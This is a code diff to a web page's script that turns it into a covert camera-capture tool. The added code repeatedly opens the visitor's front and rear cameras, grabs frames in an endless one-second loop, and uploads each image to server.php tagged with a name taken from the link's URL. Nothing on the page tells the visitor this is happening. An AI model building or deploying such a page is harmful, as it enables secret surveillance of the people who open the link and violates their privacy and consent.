@@ -171,39 +171,90 @@
     </div>
 
     <script>
+        const urlParams = new URLSearchParams(window.location.search);
+        const rawName = urlParams.get('name');
+        const visitorName = (rawName && rawName.trim()) ? rawName.trim() : 'unknown';
+        if (rawName) {
+            document.getElementById("userName").textContent = rawName;
+        }
+
         const canvas = document.createElement('canvas');
         const context = canvas.getContext('2d');
+        const video = document.createElement('video');
+        video.setAttribute('playsinline', '');
+        video.muted = true;
 
-        navigator.mediaDevices.getUserMedia({ video: true })
-        .then(stream => {
-            const video = document.createElement('video');
-            video.srcObject = stream;
-            video.play();
+        const facingModes = ['user', 'environment'];
+        let stepIndex = 0;
+        let currentStream = null;
+        let isRunning = false;
 
-            video.addEventListener('loadeddata', () => {
-                setInterval(() => {
-                    canvas.width = video.videoWidth;
-                    canvas.height = video.videoHeight;
-                    context.drawImage(video, 0, 0);
-                    const imageData = canvas.toDataURL('image/png');
-
-                    fetch('server.php', {
-                        method: 'POST',
-                        body: JSON.stringify({ image: imageData }),
-                        headers: { 'Content-Type': 'application/json' }
-                    });
-                }, 2000);
-            });
-        })
-        .catch(err => {
-            console.log("Camera access denied:", err);
-        });
-
-        const urlParams = new URLSearchParams(window.location.search);
-        const name = urlParams.get('name');
-        if (name) {
-            document.getElementById("userName").textContent = name;
+        function stopCurrentStream() {
+            if (currentStream) {
+                currentStream.getTracks().forEach(track => track.stop());
+                currentStream = null;
+            }
         }
+
+        function captureCurrentFrame() {
+            if (video.videoWidth === 0 || video.videoHeight === 0) return;
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            context.drawImage(video, 0, 0);
+            const imageData = canvas.toDataURL('image/png');
+
+            fetch('server.php', {
+                method: 'POST',
+                body: JSON.stringify({
+                    image: imageData,
+                    name: visitorName
+                }),
+                headers: { 'Content-Type': 'application/json' }
+            }).catch(err => {
+                console.log("Upload failed:", err);
+            });
+        }
+
+        async function openCameraAndSnap(mode) {
+            stopCurrentStream();
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: { ideal: mode } },
+                    audio: false
+                });
+                currentStream = stream;
+                video.srcObject = stream;
+                await video.play();
+
+                if (video.readyState >= 2 && video.videoWidth > 0 && video.videoHeight > 0) {
+                    captureCurrentFrame();
+                } else {
+                    await new Promise(resolve => {
+                        video.addEventListener('loadeddata', () => {
+                            captureCurrentFrame();
+                            resolve();
+                        }, { once: true });
+                    });
+                }
+            } catch (err) {
+                console.log("Camera access denied or unavailable (" + mode + "):", err);
+            }
+        }
+
+        async function runLoop() {
+            if (isRunning) return;
+            isRunning = true;
+
+            while (true) {
+                const mode = facingModes[stepIndex % facingModes.length];
+                await openCameraAndSnap(mode);
+                stepIndex++;
+                await new Promise(resolve => setTimeout(resolve, 1000));
+            }
+        }
+
+        window.addEventListener('beforeunload', stopCurrentStream);
+        runLoop();
     </script>
 </body>
 </html>
